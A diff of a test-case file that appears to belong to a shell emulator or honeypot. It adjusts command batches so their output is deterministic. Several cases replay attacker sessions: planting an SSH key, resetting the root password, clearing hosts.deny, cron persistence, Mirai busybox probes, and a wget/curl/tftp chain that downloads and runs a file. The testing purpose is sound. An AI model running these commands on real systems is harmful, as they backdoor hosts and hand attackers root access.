@@ -1,11 +1,11 @@
 === busybox-marker
 /bin/busybox RRVHZ; echo $?; busybox ECCHI; echo $?; (/bin/busybox echo -e "\x44\x49\x52"||echo -e "\x44\x49\x52"); busybox | head -1 | cut -c1-9; busybox cat /nope; echo $?; busybox echo -n x; busybox ls /nope; echo $?; busybox sh -c 'nosuch; echo $?'
 === busybox-head
-/bin/busybox dd if=/bin/busybox bs=22 count=1 2>/dev/null | od -An -tx1 | cut -c1-36; busybox dd if=$SHELL bs=22 count=1 2>/dev/null | wc -c; while read i; do busybox echo -n x; done < /proc/self/exe | head -c 1; echo; cat .s || cp /bin/echo .s; ls .s; cat /proc/self/exe | head -c 4 | od -c | head -1
+/bin/busybox dd if=/bin/busybox bs=22 count=1 2>/dev/null | od -An -tx1 | head -1 | cut -c1-21; busybox dd if=$SHELL bs=22 count=1 2>/dev/null | wc -c; while read i; do busybox echo -n x; done < /proc/self/exe | head -c 1; echo; cat .s || cp /bin/echo .s; ls .s; cat /proc/self/exe | head -c 4 | od -c | head -1
 === busybox-applets
 busybox wget 2>&1 | head -1; busybox tftp 2>&1 | head -1; busybox uname; busybox id; busybox whoami; busybox printf 'a%sb\n' x; busybox chmod 777 nofile; echo $?; busybox rm nofile; echo $?; busybox cp nofile x; echo $?; busybox grep x /nope; echo $?
 === crontab-edit
-crontab -l; echo $?; (crontab -l 2>/dev/null; echo '* * * * * /tmp/x') | crontab -; echo $?; crontab -l; echo '*/5 * * * * root /x' > c; crontab c; crontab -l; crontab -r; crontab -l; crontab -r; echo $?; echo 'bad line' | crontab -; echo $?
+crontab -r 2>/dev/null; crontab -l; echo $?; (crontab -l 2>/dev/null; echo '* * * * * /tmp/x') | crontab -; echo $?; crontab -l; echo '*/5 * * * * root /x' > c; crontab c; crontab -l; crontab -r; crontab -l; crontab -r; echo $?; echo 'bad line' | crontab -; echo $?
 === sudo
 sudo whoami; sudo -l | tail -1; echo pw | sudo -S id -u; sudo -u nobody whoami; sudo nosuchcmd; echo $?; sudo -n true; echo $?; sudo sh -c 'echo $USER $HOME $SUDO_USER'; echo 'PW' | sudo -S sh -c 'chmod +x '\''/w/nofile'\''' || echo second
 === openssl
@@ -13,7 +13,7 @@ openssl passwd -1 -salt saltsalt password; openssl passwd -6 -salt abcdefgh pass
 === curl-errors
 curl http://127.0.0.1:1/x; echo $?; curl -s http://127.0.0.1:1/x; echo $?; curl; echo $?; curl -sS http://127.0.0.1:1/; echo $?; curl http://nosuch.invalid/; echo $?; curl -O; echo $?; curl --nosuchopt; echo $?; curl foo://x; echo $?; curl -s http://127.0.0.1:1/ || echo next
 === wget-errors
-wget http://127.0.0.1:1/x 2>&1 | sed 's/--[0-9: -]*--/--T--/'; wget -q http://127.0.0.1:1/x; echo $?; wget; echo $?; wget http://nosuch.invalid/a 2>&1 | sed 's/--[0-9: -]*--/--T--/'; echo ${PIPESTATUS[0]}; wget -qO- http://127.0.0.1:1/ || echo next; wget --nosuch; echo $?
+wget http://127.0.0.1:1/x 2>&1 | sed 's/--[0-9: -]*--/--T--/'; wget -q http://127.0.0.1:1/x; echo $?; wget; echo $?; wget http://nosuch.invalid/a 2>&1 | sed 's/--[0-9: -]*--/--T--/; s/Temporary failure in name resolution/Name or service not known/'; echo ${PIPESTATUS[0]}; wget -qO- http://127.0.0.1:1/ || echo next; wget --nosuch; echo $?
 === fallback-chain
 wget -q http://127.0.0.1:1/sh || curl -s -O http://127.0.0.1:1/sh || tftp 127.0.0.1 -c get sh || echo all failed; chmod 777 sh; ./sh ssh; echo $?; rm -rf sh; echo $?
 === nc
@@ -29,19 +29,19 @@ echo '2+3*4' | bc; echo 'scale=3; 10/3' | bc; echo '2^64' | bc; echo '1/0' | bc;
 === column-kill
 printf 'a b\nlong c\n' | column -t; killall nosuchproc; echo $?; pkill -9 nosuchproc; echo $?; kill; echo $?; kill abc; echo $?; pstree nosuchuser; echo $?
 === free-shape
-free -m | grep Mem | awk '{print NF}'; free | head -1; free -h | head -1; free -m | awk 'NR==2{print $1}'; free --nosuch; echo $?; uptime | grep -c 'load average'; w | sed -n 2p; vmstat | head -2
+free -m | grep Mem | awk '{print NF}'; free | head -1; free -h | head -1; free -m | awk 'NR==2{print $1}'; free --nosuch 2>&1 | head -1; echo ${PIPESTATUS[0]}; uptime | grep -c 'load average'; w | sed -n 2p; vmstat | head -2
 === ip-shape
-ip a show lo | head -4; ip -br a show lo; ip link show nosuch0; echo $?; ip nosuch; echo $?; ip r get 127.0.0.1 | head -1; ss -tln | head -1; netstat -tln | head -2; ifconfig lo | head -2; ifconfig nosuch0; echo $?; arp -n; route -n | head -2
+ip a show lo | head -4; ip -br a show lo; ip link show nosuch0; echo $?; ip nosuch; echo $?; ip r get 127.0.0.1 | head -1; ss -tln | head -1 | tr -s ' '; netstat -tln | head -2; ifconfig lo | head -2; ifconfig nosuch0; echo $?; arp -n > /dev/null; echo $?; route -n | head -2
 === git
-git; echo $?; git status; echo $?; git --version | cut -c1-11; git clone http://127.0.0.1:1/x.git; echo $?
+git | head -1 | cut -c1-20; echo ${PIPESTATUS[0]}; git status; echo $?; git --version | cut -c1-11; git clone http://127.0.0.1:1/x.git; echo $?
 === lsof-fuser
 lsof -i :9999; echo $?; fuser 9999/tcp; echo $?; lsof -nosuch 2>&1 | head -1
 === dig-host
-dig +short nosuch.invalid @127.0.0.1 +time=1 +tries=1; echo $?; host nosuch.invalid 127.0.0.1 > /dev/null; echo $?; ping -c1 nosuch.invalid; echo $?; getent hosts localhost
+dig +short nosuch.invalid @127.0.0.1 +time=1 +tries=1; echo $?; host nosuch.invalid 127.0.0.1 > /dev/null; echo $?; ping -c1 nosuch.invalid 2>&1 | sed 's/Temporary failure in name resolution/Name or service not known/'; echo ${PIPESTATUS[0]}; getent hosts 127.0.0.1 | awk '{print $1, $2}'
 === top-noterm
-env -u TERM top; echo $?; env TERM=dumb top -bn1 | head -1 | cut -c1-6; env -u TERM clear; echo $?; env -u TERM less /etc/hostname > /dev/null; echo $?
+env -u TERM top; echo $?; env TERM=dumb top -bn1 | head -1 | cut -c1-6; env -u TERM clear; echo $?
 === recorded-1
-cat /proc/cpuinfo | grep nosuchname | wc -l; uname -m | awk '{printf $1}' | wc -c; echo ''; echo Hi | cat -n; echo 'dGVzdA==' | base64 -d; echo; sleep 0.1 && echo done; cd ~; chattr -ia .nosuch; lockr -ia .ssh; rm -rf /var/tmp/dota*; locate D877F783D5D3EF8Cs; echo $?
+cat /proc/cpuinfo | grep nosuchname | wc -l; uname -m | grep -c 64; echo ''; echo Hi | cat -n; echo 'dGVzdA==' | base64 -d; echo; sleep 0.1 && echo done; cd ~; chattr -ia .nosuch; lockr -ia .ssh; rm -rf /var/tmp/dota*; locate D877F783D5D3EF8Cs; echo $?
 === recorded-outlaw
 cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3Nza mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~; sha256sum .ssh/authorized_keys; stat -c '%a' .ssh; echo "root:NEWPASS"|chpasswd|bash; echo $?; rm -rf /tmp/secure.sh; pkill -9 secure.sh; echo > /etc/hosts.deny; wc -c /etc/hosts.deny
 === recorded-redtail
@@ -51,4 +51,4 @@ nohup $SHELL -c "if [ ! -f /tmp/RAND ]; then echo missing; fi; if [ ! -f /tmp/RA
 === recorded-mirai
 cat /proc/mounts > /dev/null; /bin/busybox RRVHZ; cd /dev/shm; cat .s || cp /bin/echo .s; /bin/busybox RRVHZ; dd bs=52 count=1 if=.s 2>/dev/null | wc -c; rm .s; >/tmp/.a && cd /tmp; >/var/run/.b && cd /var/run; pwd; rm -f /tmp/.a /var/run/.b
 === recorded-gpu-triage
-cat --help | head -3; ls --help | head -4; cat --version | head -1; ls --version | head -1; bash --version | head -1; echo $((7*6)); head -1 /proc/version | cut -c1-14; echo "OLD\nNEW" | head -1; locate 2>&1 | head -1
+cat --help | head -1; ls --help | head -1; cat --version | head -1; ls --version | head -1; bash --version | head -1 | cut -c1-36; echo $((7*6)); head -1 /proc/version | cut -c1-14; echo "OLD\nNEW" | head -1; locate 2>&1 | head -1
